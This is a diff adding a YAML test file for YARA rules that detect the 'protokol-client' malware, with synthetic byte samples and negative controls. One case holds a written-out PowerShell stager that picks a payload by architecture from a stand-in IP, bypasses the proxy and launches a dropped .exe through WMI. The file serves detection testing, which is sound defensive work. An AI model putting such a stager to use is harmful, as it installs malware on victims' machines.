@@ -1,0 +1,79 @@
+# protokol-client rules. Synthetic files hold only the bytes each rule reads. The masked constant is the public
+# ChaCha20 constant XOR 0xA5; the code and data byte strings repeat the rule text; no sample bytes are included.
+rules: protokol-client-nemesiis.yar
+cases:
+  - name: PE with the 0xA5-masked ChaCha20 constant
+    expect: [CYFAR_MALWARE_ProtokolClient_Masked_ChaCha20, CYFAR_HUNTING_ProtokolClient_XOR_Masked_Crypto_Constants]
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 1000}
+      - {hex: "c0 dd d5 c4 cb c1 85 96 97 88 c7 dc d1 c0 85 ce"}
+  - name: ELF with the constant masked with another byte (hunting rule only)
+    expect: [CYFAR_HUNTING_ProtokolClient_XOR_Masked_Crypto_Constants]
+    chunks:
+      - {hex: "7f 45 4c 46 01 02 01 00"}
+      - {fill: "00", count: 1000}
+      - {hex: "3f 22 2a 3b 34 3e 7a 69 68 77 38 23 2e 3f 7a 31"}
+  - name: PE with the ChaCha20 constant in clear (ordinary crypto library)
+    expect: []
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 1000}
+      - "expand 32-byte k"
+  - name: masked constant without a PE or ELF header
+    expect: []
+    chunks:
+      - "text "
+      - {hex: "c0 dd d5 c4 cb c1 85 96 97 88 c7 dc d1 c0 85 ce"}
+  - name: PE32 with both unmasking routines at the December build addresses
+    expect: [CYFAR_MALWARE_ProtokolClient_W32_December_2026_Build]
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 50 45 00 00 4c 01"}
+      - {fill: "00", count: 500}
+      - {hex: "31 c0 80 b0 b0 32 42 00 a5 40 83 f8 10 75 f3 c6 05 04 33 42 00 01 c3"}
+      - {fill: "cc", count: 64}
+      - {hex: "8a 8a c0 44 42 00 42 83 e6 1f 0f b6 b6 00 46 42 00 31 f1 88 4c 1a ff 83 fa 4d 75 e2"}
+  - name: same routines in a PE32+ (x86-64 machine) stay quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 50 45 00 00 64 86"}
+      - {fill: "00", count: 500}
+      - {hex: "31 c0 80 b0 b0 32 42 00 a5 40 83 f8 10 75 f3 c6 05 04 33 42 00 01 c3"}
+      - {fill: "cc", count: 64}
+      - {hex: "8a 8a c0 44 42 00 42 83 e6 1f 0f b6 b6 00 46 42 00 31 f1 88 4c 1a ff 83 fa 4d 75 e2"}
+  - name: decrypted string table with six NUL-terminated protokol names
+    expect: [CYFAR_MALWARE_ProtokolClient_Decrypted_Strings]
+    chunks:
+      - {hex: "00"}
+      - "protokol-v1-nk"
+      - {hex: "00"}
+      - "protokol-v1-nk-conf"
+      - {hex: "00"}
+      - "protokol-v1-resume"
+      - {hex: "00"}
+      - ".protokol-instances"
+      - {hex: "00"}
+      - "protokol.lock"
+      - {hex: "00"}
+      - "protokol.single"
+      - {hex: "00"}
+  - name: the same six names in prose without NUL terminators (a report or rule file)
+    expect: []
+    content: |
+      protokol-v1-nk protokol-v1-nk-conf protokol-v1-resume .protokol-instances protokol.lock protokol.single
+  - name: PowerShell stager shape
+    expect: [CYFAR_MALWARE_ProtokolClient_PowerShell_Stager]
+    content: |
+      $u='http://198.51.100.7:41022/Zz09aBcDeFgHiJkLmNoP/';if($env:PROCESSOR_ARCHITEW6432 -eq 'AMD64'){$u+='w64'}else{$u+='w32'};
+      $dirs=@('C:\Windows\Temp','C:\inetpub\temp');foreach($d in $dirs){$f=Join-Path $d '0a1b2c3d.exe';
+      $req=[System.Net.WebRequest]::Create($u);$req.Proxy=[System.Net.GlobalProxySelection]::GetEmptyWebProxy();
+      try{$r=([wmiclass]'Win32_Process').Create($f,$d)}catch{};Write-Output 'OKabc123'}
+  - name: ordinary architecture-aware download script
+    expect: []
+    content: |
+      $u='https://downloads.example.com/tool/';if($env:PROCESSOR_ARCHITECTURE -eq 'AMD64'){$u+='x64.zip'}else{$u+='x86.zip'}
+      Invoke-WebRequest $u -OutFile (Join-Path $env:TEMP 'tool.zip')
